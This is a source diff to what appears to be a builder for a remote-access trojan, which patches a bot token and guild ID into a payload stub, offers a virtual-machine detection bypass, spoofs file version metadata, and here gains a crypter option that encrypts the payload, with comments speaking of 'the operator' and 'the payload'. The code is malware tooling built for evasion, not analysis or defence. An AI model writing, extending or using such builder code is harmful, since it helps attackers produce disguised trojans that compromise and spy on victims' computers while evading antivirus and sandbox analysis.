@@ -345,21 +345,37 @@ namespace builder
                 outPath = dialog.FileName;
             }
             bool allowVm = chkBypassVm.Checked;
+            bool encrypt = chkEncrypt.Checked;
             SetBuilding(true);
             SetStatus("Building...", Neutral);
             // dnlib cannot rewrite a file that is loaded, and BeginUpdateResource cannot touch a
             // file another handle holds, so the work happens on a temp copy and lands in one move.
             string temporary = Path.Combine(Path.GetTempPath(), "ratbuild-" + Guid.NewGuid().ToString("N") + ".exe");
+            string encryptionNote = null;
             try
             {
                 await Task.Run(delegate
                 {
                     try
                     {
+                        // order matters: the token and guild patch rewrites managed literals,
+                        // so it has to run on the plain assembly. Encryption wraps whatever the
+                        // earlier steps produced, and would make those literals unreachable.
                         Patch(stub, temporary, token, guild, allowVm);
                         if (metadata != null)
                         {
                             VersionInfo.Apply(temporary, metadata);
+                        }
+                        if (encrypt)
+                        {
+                            string note;
+                            if (Crypter.Apply(temporary, outPath, out note))
+                            {
+                                return;
+                            }
+                            // a missing compiler must not cost the operator the whole build;
+                            // the payload is still usable, just without the wrapper
+                            encryptionNote = note;
                         }
                         File.Copy(temporary, outPath, true);
                     }
@@ -371,11 +387,20 @@ namespace builder
                         }
                     }
                 });
-                SetStatus("Done. " + outPath, Success);
+                if (encryptionNote == null)
+                {
+                    SetStatus("Done. " + outPath, Success);
+                }
+                else
+                {
+                    SetStatus("Saved unencrypted: " + encryptionNote, Error);
+                }
             }
             catch (Exception error)
             {
-                SetStatus("Build failed: " + error.Message, Error);
+                Exception root = error;
+                while (root.InnerException != null) root = root.InnerException;
+                SetStatus("Build failed: " + root.Message, Error);
             }
             finally
             {
@@ -395,6 +420,7 @@ namespace builder
             txtOutput.ReadOnly = active;
             chkShowToken.Enabled = !active;
             chkBypassVm.Enabled = !active;
+            chkEncrypt.Enabled = !active;
             chkSpoof.Enabled = !active;
             btnRandomize.Enabled = !active && chkSpoof.Checked;
             grpMetadata.Enabled = !active && chkSpoof.Checked;
